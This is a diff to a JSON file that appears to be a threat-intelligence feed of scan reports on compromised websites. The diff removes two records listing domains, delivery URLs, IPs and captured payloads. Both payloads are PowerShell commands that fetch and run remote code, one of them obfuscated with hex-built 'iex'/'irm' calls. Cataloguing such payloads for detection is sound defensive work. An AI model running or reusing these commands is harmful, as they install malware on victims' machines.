@@ -6435,40 +6435,5 @@
     ],
     "ReportId": "cmx3sd38408i00omlaoyiu1k4",
     "ScannedAt": "2026-11-30T21:34:25.451000+00:00"
-  },
-  {
-    "UrlDomain": "tomboogerd.nl",
-    "DeliveryUrl": [
-      "apyo.org"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "185.103.156.5"
-    ],
-    "Related": [],
-    "Payload": "powershell \"for(){$kbkb={&($($bahz='';(0x69, 0x65, 0x78)|%{$bahz=$bahz+[char]$_};$bahz)) $($u='https://' + 'apyo[.]org/lT29'; & {&($($etzn='';(0x69, 0x72, 0x6d)|%{$etzn=$etzn+[char]$_};$etzn)) $u})}; $x={& $kbkb}; & $x;break}\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx3s2uyv08550oml9gayu5t4",
-    "ScannedAt": "2026-11-30T21:26:28.256000+00:00"
-  },
-  {
-    "UrlDomain": "comfortzonemysore.com",
-    "DeliveryUrl": [
-      "codes-veri.beer",
-      "script.google.com",
-      "softify.lat"
-    ],
-    "PayloadUrl": [
-      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
-      "https://softify.lat/w/8ecec3ba"
-    ],
-    "IP": [
-      "31.97.229.30"
-    ],
-    "Related": [],
-    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx3rzqcx07ye0omlhr73l324",
-    "ScannedAt": "2026-11-30T21:24:02.295000+00:00"
   }
 ]
